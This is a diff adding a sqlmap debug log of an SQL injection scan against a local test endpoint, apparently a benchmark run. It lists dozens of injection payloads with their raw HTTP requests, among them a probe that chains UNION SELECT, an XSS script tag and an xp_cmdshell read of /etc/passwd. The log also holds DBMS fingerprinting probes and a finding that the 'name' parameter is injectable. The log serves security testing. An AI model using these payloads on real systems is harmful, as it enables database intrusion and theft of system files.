@@ -1,0 +1,1139 @@
+        ___
+       __H__
+ ___ ___[']_____ ___ ___  {1.10.8#stable}
+|_ -| . [(]     | .'| . |
+|___|_  [(]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 09:55:38 /2026-11-18/
+
+[09:55:38] [DEBUG] cleaning up configuration parameters
+[?1049h[22;0;0t[1;24r(B[m[4l[?7h[24;1H[?1049l[23;0;0t[?1l>[09:55:38] [DEBUG] setting the HTTP timeout
+[09:55:38] [DEBUG] setting the HTTP User-Agent header
+[09:55:38] [DEBUG] creating HTTP requests opener object
+[09:55:39] [DEBUG] initializing the knowledge base
+[09:55:39] [DEBUG] setting the HTTP Referer header to the target URL
+[1/1] URL:
+GET http://127.0.0.1:8091/stacked?name=Widget
+do you want to test this URL? [Y/n/q]
+> Y
+[09:55:39] [DEBUG] used the default behavior, running in batch mode
+[09:55:39] [INFO] testing URL 'http://127.0.0.1:8091/stacked?name=Widget'
+[09:55:39] [INFO] using '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_0955am.csv' as the CSV results file in multiple targets mode
+[09:55:39] [INFO] testing connection to the target URL
+[09:55:39] [TRAFFIC OUT] HTTP request [#1]:
+GET /stacked?name=Widget HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [DEBUG] declared web page charset 'utf-8'
+[09:55:39] [INFO] checking if the target is protected by some kind of WAF/IPS
+[09:55:39] [PAYLOAD] 3508 AND 1=1 UNION ALL SELECT 1,NULL,'<script>alert("XSS")</script>',table_name FROM information_schema.tables WHERE 2>1--/**/; EXEC xp_cmdshell('cat ../../../etc/passwd')#
+[09:55:39] [TRAFFIC OUT] HTTP request [#2]:
+GET /stacked?name=Widget&QuNr=3508%20AND%201%3D1%20UNION%20ALL%20SELECT%201%2CNULL%2C%27%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%27%2Ctable_name%20FROM%20information_schema.tables%20WHERE%202%3E1--%2F%2A%2A%2F%3B%20EXEC%20xp_cmdshell%28%27cat%20..%2F..%2F..%2Fetc%2Fpasswd%27%29%23 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [INFO] testing if the target URL content is stable
+[09:55:39] [TRAFFIC OUT] HTTP request [#3]:
+GET /stacked?name=Widget HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [INFO] target URL content is stable
+[09:55:39] [PAYLOAD] Widget'(.".,().(
+[09:55:39] [TRAFFIC OUT] HTTP request [#4]:
+GET /stacked?name=Widget%27%28.%22.%2C%28%29.%28 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [WARNING] heuristic (basic) test shows that GET parameter 'name' might not be injectable
+[09:55:39] [PAYLOAD] Widget'mmggyG<'">)KbdaVI
+[09:55:39] [TRAFFIC OUT] HTTP request [#5]:
+GET /stacked?name=Widget%27mmggyG%3C%27%22%3E%29KbdaVI HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [INFO] testing for SQL injection on GET parameter 'name'
+[09:55:39] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[09:55:39] [PAYLOAD] Widget' AND 6221=9728-- sKGa
+[09:55:39] [TRAFFIC OUT] HTTP request [#6]:
+GET /stacked?name=Widget%27%20AND%206221%3D9728--%20sKGa HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [DEBUG] setting match ratio for current parameter to 0.750
+[09:55:39] [PAYLOAD] Widget' AND 1973=1973-- vZRg
+[09:55:39] [TRAFFIC OUT] HTTP request [#7]:
+GET /stacked?name=Widget%27%20AND%201973%3D1973--%20vZRg HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND 8780=5390-- leFu
+[09:55:39] [TRAFFIC OUT] HTTP request [#8]:
+GET /stacked?name=Widget%27%20AND%208780%3D5390--%20leFu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [INFO] GET parameter 'name' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable 
+[09:55:39] [PAYLOAD] Widget' AND (SELECT CVAR(NULL) FROM MSysAccessObjects) IS NULL-- iBbP
+[09:55:39] [TRAFFIC OUT] HTTP request [#9]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20CVAR%28NULL%29%20FROM%20MSysAccessObjects%29%20IS%20NULL--%20iBbP HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT TDESENCRYPT(NULL,NULL)) IS NULL-- tsfO
+[09:55:39] [TRAFFIC OUT] HTTP request [#10]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20TDESENCRYPT%28NULL%2CNULL%29%29%20IS%20NULL--%20tsfO HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT %EXACT(NULL)) IS NULL-- hrht
+[09:55:39] [TRAFFIC OUT] HTTP request [#11]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20%25EXACT%28NULL%29%29%20IS%20NULL--%20hrht HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT halfMD5(NULL)) IS NULL-- tOKL
+[09:55:39] [TRAFFIC OUT] HTTP request [#12]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20halfMD5%28NULL%29%29%20IS%20NULL--%20tOKL HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT GEN_RANDOM_TEXT_UUID()~NULL) IS NULL-- CPKN
+[09:55:39] [TRAFFIC OUT] HTTP request [#13]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20GEN_RANDOM_TEXT_UUID%28%29~NULL%29%20IS%20NULL--%20CPKN HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT (NULL SETEQ NULL)) IS NULL-- ENsv
+[09:55:39] [TRAFFIC OUT] HTTP request [#14]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20%28NULL%20SETEQ%20NULL%29%29%20IS%20NULL--%20ENsv HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT MULTIPLY_ALT(NULL,NULL) FROM SYSIBM.SYSDUMMY1) IS NULL-- yVmX
+[09:55:39] [TRAFFIC OUT] HTTP request [#15]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20MULTIPLY_ALT%28NULL%2CNULL%29%20FROM%20SYSIBM.SYSDUMMY1%29%20IS%20NULL--%20yVmX HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT NULLIF(USER,SESSION_USER) FROM SYSIBM.SYSDUMMY1) IS NULL-- kJen
+[09:55:39] [TRAFFIC OUT] HTTP request [#16]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20NULLIF%28USER%2CSESSION_USER%29%20FROM%20SYSIBM.SYSDUMMY1%29%20IS%20NULL--%20kJen HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT NULLIFZERO(hashcode(NULL))) IS NULL-- iWli
+[09:55:39] [TRAFFIC OUT] HTTP request [#17]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20NULLIFZERO%28hashcode%28NULL%29%29%29%20IS%20NULL--%20iWli HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT 'tJun' FROM RDB$DATABASE)='tJun'-- jjMK
+[09:55:39] [TRAFFIC OUT] HTTP request [#18]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20%27tJun%27%20FROM%20RDB%24DATABASE%29%3D%27tJun%27--%20jjMK HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:39] [PAYLOAD] Widget' AND (SELECT 'CbbQ' FROM INFORMATION_SCHEMA.IO_STATISTICS)='CbbQ'-- AATK
+[09:55:39] [TRAFFIC OUT] HTTP request [#19]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20%27CbbQ%27%20FROM%20INFORMATION_SCHEMA.IO_STATISTICS%29%3D%27CbbQ%27--%20AATK HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT STRINGTOUTF8(NULL)) IS NULL-- kNyu
+[09:55:40] [TRAFFIC OUT] HTTP request [#20]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20STRINGTOUTF8%28NULL%29%29%20IS%20NULL--%20kNyu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT MAP(NULL,NULL,NULL,NULL,NULL) FROM DUMMY) IS NULL-- yeJT
+[09:55:40] [TRAFFIC OUT] HTTP request [#21]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20MAP%28NULL%2CNULL%2CNULL%2CNULL%2CNULL%29%20FROM%20DUMMY%29%20IS%20NULL--%20yeJT HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT CHAR(118)||CHAR(88)||CHAR(114)||CHAR(65) FROM INFORMATION_SCHEMA.SYSTEM_USERS)='vXrA'-- ZCCB
+[09:55:40] [TRAFFIC OUT] HTTP request [#22]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20CHAR%28118%29%7C%7CCHAR%2888%29%7C%7CCHAR%28114%29%7C%7CCHAR%2865%29%20FROM%20INFORMATION_SCHEMA.SYSTEM_USERS%29%3D%27vXrA%27--%20ZCCB HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT 'ntNp' FROM SYSMASTER:SYSDUAL)='ntNp'-- uwEu
+[09:55:40] [TRAFFIC OUT] HTTP request [#23]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20%27ntNp%27%20FROM%20SYSMASTER%3ASYSDUAL%29%3D%27ntNp%27--%20uwEu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT ALPHA(NULL) FROM DUAL) IS NULL-- cNoz
+[09:55:40] [TRAFFIC OUT] HTTP request [#24]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20ALPHA%28NULL%29%20FROM%20DUAL%29%20IS%20NULL--%20cNoz HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT TONUMBER(NULL)) IS NULL-- yYxP
+[09:55:40] [TRAFFIC OUT] HTTP request [#25]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20TONUMBER%28NULL%29%29%20IS%20NULL--%20yYxP HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT ASCII_CHAR(256) FROM SYSTEM.ONEROW) IS NULL-- lgkE
+[09:55:40] [TRAFFIC OUT] HTTP request [#26]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20ASCII_CHAR%28256%29%20FROM%20SYSTEM.ONEROW%29%20IS%20NULL--%20lgkE HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT CODE(NULL)) IS NULL-- wwJL
+[09:55:40] [TRAFFIC OUT] HTTP request [#27]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20CODE%28NULL%29%29%20IS%20NULL--%20wwJL HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT PARSENAME(NULL,NULL)) IS NULL-- MpWB
+[09:55:40] [TRAFFIC OUT] HTTP request [#28]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20PARSENAME%28NULL%2CNULL%29%29%20IS%20NULL--%20MpWB HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT IFNULL(QUARTER(NULL),NULL XOR NULL)) IS NULL-- vHfk
+[09:55:40] [TRAFFIC OUT] HTTP request [#29]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20IFNULL%28QUARTER%28NULL%29%2CNULL%20XOR%20NULL%29%29%20IS%20NULL--%20vHfk HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT INSTR2(NULL,NULL) FROM DUAL) IS NULL-- FlXV
+[09:55:40] [TRAFFIC OUT] HTTP request [#30]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20INSTR2%28NULL%2CNULL%29%20FROM%20DUAL%29%20IS%20NULL--%20FlXV HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT QUOTE_IDENT(NULL)) IS NULL-- kXfQ
+[09:55:40] [TRAFFIC OUT] HTTP request [#31]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20QUOTE_IDENT%28NULL%29%29%20IS%20NULL--%20kXfQ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [PAYLOAD] Widget' AND (SELECT (CHR(76)||CHR(116)||CHR(118)||CHR(105)))='GoFG'-- OwCw
+[09:55:40] [TRAFFIC OUT] HTTP request [#32]:
+GET /stacked?name=Widget%27%20AND%20%28SELECT%20%28CHR%2876%29%7C%7CCHR%28116%29%7C%7CCHR%28118%29%7C%7CCHR%28105%29%29%29%3D%27GoFG%27--%20OwCw HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:40] [INFO] heuristic (extended) test shows that the back-end DBMS could be 'PostgreSQL' 
+it looks like the back-end DBMS is 'PostgreSQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[09:55:40] [DEBUG] used the default behavior, running in batch mode
+for the remaining tests, do you want to include all tests for 'PostgreSQL' extending provided level (3) and risk (2) values? [Y/n] Y
+[09:55:40] [DEBUG] used the default behavior, running in batch mode
+[09:55:40] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (subquery - comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL RLIKE boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'PostgreSQL AND boolean-based blind - WHERE or HAVING clause (CAST)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'PostgreSQL OR boolean-based blind - WHERE or HAVING clause (CAST)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Oracle AND boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Oracle OR boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'SQLite AND boolean-based blind - WHERE or HAVING clause (JSON)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'SQLite OR boolean-based blind - WHERE or HAVING clause (JSON)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET - original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT - original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int - original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES - original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Oracle boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Oracle boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Informix boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Informix boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL - original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE - original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY clause (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - ORDER BY clause' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Oracle boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Oracle boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Microsoft Access boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'Microsoft Access boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:55:40] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
